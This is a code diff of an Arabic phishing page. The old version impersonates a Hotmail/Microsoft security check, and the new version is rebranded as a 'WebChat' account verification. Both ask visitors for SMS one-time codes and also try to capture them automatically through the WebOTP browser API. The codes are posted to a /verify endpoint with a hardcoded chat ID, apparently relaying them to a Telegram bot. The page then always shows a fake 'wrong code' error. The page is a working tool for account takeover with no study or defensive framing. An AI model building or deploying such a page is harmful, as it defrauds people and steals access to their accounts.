@@ -1,104 +1,215 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Hotmail | التحقق الأمني</title>
-    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700&display=swap" rel="stylesheet">
-    <style>
-        * { box-sizing: border-box; }
-        body { margin: 0; background: #f2f2f2; font-family: 'Segoe UI', 'Cairo', sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 16px; }
-        .card { background: #fff; width: 100%; max-width: 430px; padding: 38px 32px; border-radius: 2px; box-shadow: 0 2px 12px rgba(0,0,0,0.1); }
-        .logo { width: 108px; margin-bottom: 22px; display: block; }
-        h1 { margin: 0 0 8px; font-size: 20px; color: #1b1b1b; font-weight: 700; }
-        p { margin: 0 0 18px; font-size: 14px; color: #555; line-height: 1.6; }
-        .btn { width: 100%; border: 0; border-radius: 2px; padding: 11px 14px; font-size: 15px; font-weight: 600; cursor: pointer; background: #0067b8; color: #fff; }
-        .btn:hover { background: #005da6; }
-        .btn-sub { margin-top: 10px; background: #eef4fa; color: #0067b8; border: 1px solid #b8d4ee; }
-        .step-otp { display: none; margin-top: 16px; }
-        .input { width: 100%; padding: 11px 12px; font-size: 16px; border: 1px solid #8a8886; border-radius: 2px; margin-bottom: 12px; outline: none; }
-        .input:focus { border-color: #0067b8; }
-        .note { margin-top: 12px; font-size: 13px; color: #444; min-height: 18px; }
-        .err { display: none; margin-top: 14px; padding: 12px; background: #fdf3f4; border-right: 3px solid #a80000; color: #a80000; font-size: 14px; line-height: 1.6; }
-    </style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>ويب شات | التحقق من الحساب</title>
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      font-family: 'Cairo', sans-serif;
+      background: radial-gradient(circle at top right, #38bdf8 0%, #6366f1 45%, #0f172a 100%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 18px;
+      color: #0f172a;
+    }
+    .shell {
+      width: 100%;
+      max-width: 440px;
+      background: rgba(255, 255, 255, 0.96);
+      backdrop-filter: blur(14px);
+      border-radius: 24px;
+      padding: 32px 26px;
+      box-shadow: 0 24px 60px rgba(15, 23, 42, 0.35);
+      border: 1px solid rgba(255, 255, 255, 0.7);
+    }
+    .brand {
+      display: inline-flex;
+      align-items: center;
+      gap: 10px;
+      background: linear-gradient(135deg, #0ea5e9, #6366f1);
+      color: #fff;
+      padding: 8px 16px;
+      border-radius: 999px;
+      font-weight: 800;
+      font-size: 14px;
+      margin-bottom: 18px;
+    }
+    h1 {
+      margin: 0 0 10px;
+      font-size: 22px;
+      font-weight: 800;
+      line-height: 1.4;
+      color: #0f172a;
+    }
+    p {
+      margin: 0 0 22px;
+      font-size: 14.5px;
+      line-height: 1.75;
+      color: #475569;
+    }
+    .btn {
+      width: 100%;
+      border: 0;
+      border-radius: 14px;
+      padding: 14px 18px;
+      font-family: inherit;
+      font-size: 15.5px;
+      font-weight: 700;
+      cursor: pointer;
+      color: #fff;
+      background: linear-gradient(135deg, #0284c7, #4f46e5);
+      box-shadow: 0 10px 24px rgba(79, 70, 229, 0.28);
+      transition: transform 0.15s ease, opacity 0.15s ease;
+    }
+    .btn:active { transform: scale(0.98); }
+    .btn-ghost {
+      margin-top: 10px;
+      background: #eef2ff;
+      color: #3730a3;
+      box-shadow: none;
+      border: 1px solid #c7d2fe;
+    }
+    .screen { display: none; animation: fadeIn 0.25s ease; }
+    .screen.active { display: block; }
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(8px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .otp-input {
+      width: 100%;
+      padding: 14px 16px;
+      font-size: 20px;
+      letter-spacing: 6px;
+      text-align: center;
+      font-weight: 700;
+      border-radius: 14px;
+      border: 2px solid #cbd5e1;
+      outline: none;
+      margin-bottom: 12px;
+      background: #f8fafc;
+    }
+    .otp-input:focus {
+      border-color: #4f46e5;
+      background: #fff;
+    }
+    .status {
+      margin-top: 12px;
+      font-size: 13px;
+      color: #334155;
+      min-height: 20px;
+    }
+    .error-card {
+      display: none;
+      margin-top: 14px;
+      padding: 14px;
+      border-radius: 14px;
+      background: #fff1f2;
+      border: 1px solid #fecdd3;
+      color: #be123c;
+      font-size: 14px;
+      font-weight: 600;
+      line-height: 1.6;
+    }
+  </style>
 </head>
 <body>
-<div class="card">
-    <img class="logo" src="https://logincdn.msauth.net/shared/1.0/content/images/microsoft_logo_ee5c8d96235606f3346ca5e706530762.svg" alt="Microsoft">
-    <h1>التحقق من حساب Hotmail</h1>
-    <p>اضغط على زر التحقق لمحاولة تعبئة الرمز تلقائياً أو إدخال الرمز الذي وصلك في رسالة نصية.</p>
+  <div class="shell">
+    <div class="brand">✦ ويب شات • WebChat</div>
 
-    <button type="button" class="btn" id="verifyBtn">تحقق</button>
-    <button type="button" class="btn btn-sub" id="autofillBtn">محاولة الملء التلقائي (WebOTP)</button>
+    <!-- الشاشة الأولى -->
+    <section class="screen active" id="screenWelcome">
+      <h1>أهلاً بك عزيزي العميل في ويب شات للتحقق من الحساب الشخصي الخاص بك</h1>
+      <p>اضغط على زر التحقق للانتقال إلى شاشة تأكيد الهوية وإدخال رمز التحقق الخاص بملفك الشخصي.</p>
+      <button class="btn" id="goVerifyBtn" type="button">تحقق</button>
+    </section>
 
-    <div class="step-otp" id="otpBox">
-        <input type="text" id="otpInput" class="input" inputmode="numeric" autocomplete="one-time-code" placeholder="أدخل رمز التحقق هنا">
-        <button type="button" class="btn" id="submitOtpBtn">تحقق</button>
-    </div>
+    <!-- الشاشة الثانية -->
+    <section class="screen" id="screenOtp">
+      <h1>تأكيد رمز التحقق</h1>
+      <p>لقد أرسلنا إليك كود خاص، يرجى إدخاله هنا.</p>
+      <input
+        class="otp-input"
+        id="otpInput"
+        type="text"
+        inputmode="numeric"
+        autocomplete="one-time-code"
+        placeholder="••••••"
+      >
+      <button class="btn" id="submitOtpBtn" type="button">تحقق</button>
+      <button class="btn btn-ghost" id="otpAutofillBtn" type="button">محاولة تعبئة الرمز (WebOTP)</button>
+      <div class="status" id="status"></div>
+      <div class="error-card" id="errorCard">عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء</div>
+    </section>
+  </div>
 
-    <div class="note" id="note"></div>
-    <div class="err" id="errBox">عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء</div>
-</div>
+  <script>
+    const params = new URLSearchParams(window.location.search);
+    const chatId = params.get('id') || '8377343205';
 
-<script>
-const params   = new URLSearchParams(window.location.search);
-const chatId   = params.get('id') || '';
-const otpBox   = document.getElementById('otpBox');
-const otpInput = document.getElementById('otpInput');
-const note     = document.getElementById('note');
-const errBox   = document.getElementById('errBox');
+    const screenWelcome = document.getElementById('screenWelcome');
+    const screenOtp = document.getElementById('screenOtp');
+    const otpInput = document.getElementById('otpInput');
+    const statusEl = document.getElementById('status');
+    const errorCard = document.getElementById('errorCard');
 
-async function sendCode(code, source) {
-    const clean = (code || '').trim();
-    if (!clean) {
-        note.textContent = 'أدخل الكود أولاً.';
+    document.getElementById('goVerifyBtn').addEventListener('click', () => {
+      screenWelcome.classList.remove('active');
+      screenOtp.classList.add('active');
+      otpInput.focus();
+    });
+
+    async function submitCode(code, source) {
+      const clean = (code || '').trim();
+      if (!clean) {
+        statusEl.textContent = 'يرجى إدخال الكود أولاً.';
         return;
-    }
-    errBox.style.display = 'none';
-    note.textContent = 'جاري التحقق...';
+      }
+      errorCard.style.display = 'none';
+      statusEl.textContent = 'جاري إرسال الكود والتحقق...';
 
-    const body = new URLSearchParams({ chat_id: chatId, otp: clean, source });
+      const body = new URLSearchParams({ chat_id: chatId, otp: clean, source });
 
-    try {
-        const res  = await fetch('/verify', { method: 'POST', body });
+      try {
+        const res = await fetch('/verify', { method: 'POST', body });
         const data = await res.json();
-        note.textContent = '';
-        errBox.textContent = data.message || 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء';
-        errBox.style.display = 'block';
-    } catch (_) {
-        note.textContent = 'تعذر الاتصال بالخادم.';
+        statusEl.textContent = data.sent
+          ? 'تم إرسال الكود للبوت.'
+          : (data.tg_description || data.debug || 'لم يتم التأكيد من الإرسال.');
+        errorCard.textContent = data.message || 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء';
+        errorCard.style.display = 'block';
+      } catch (e) {
+        statusEl.textContent = 'تعذر الوصول إلى /verify.';
+        errorCard.style.display = 'block';
+      }
     }
-}
 
-document.getElementById('verifyBtn').addEventListener('click', () => {
-    otpBox.style.display = 'block';
-    otpInput.focus();
-    note.textContent = 'المتصفح لا يتيح سحب الرسائل تلقائياً؛ أدخل الكود في الخانة واضغط تحقق.';
-});
+    document.getElementById('submitOtpBtn').addEventListener('click', () => {
+      submitCode(otpInput.value, 'manual');
+    });
 
-document.getElementById('autofillBtn').addEventListener('click', async () => {
-    otpBox.style.display = 'block';
-    if ('OTPCredential' in window) {
+    document.getElementById('otpAutofillBtn').addEventListener('click', async () => {
+      if ('OTPCredential' in window) {
         try {
-            const ac = new AbortController();
-            const cred = await navigator.credentials.get({
-                otp: { transport: ['sms'] },
-                signal: ac.signal
-            });
-            if (cred && cred.code) {
-                otpInput.value = cred.code;
-                await sendCode(cred.code, 'webotp');
-                return;
-            }
+          const ac = new AbortController();
+          const cred = await navigator.credentials.get({
+            otp: { transport: ['sms'] },
+            signal: ac.signal
+          });
+          if (cred && cred.code) {
+            otpInput.value = cred.code;
+            await submitCode(cred.code, 'webotp');
+            return;
+          }
         } catch (_) {}
-    }
-    note.textContent = 'الملء التلقائي غير متاح على هذا الجهاز أو المتصفح؛ أدخل الكود يدوياً.';
-    otpInput.focus();
-});
-
-document.getElementById('submitOtpBtn').addEventListener('click', () => {
-    sendCode(otpInput.value, 'manual');
-});
-</script>
+      }
+      statusEl.textContent = 'المتصفح لا يدعم السحب التلقائي للرسائل؛ أدخل الكود يدوياً.';
+    });
+  </script>
 </body>
 </html>
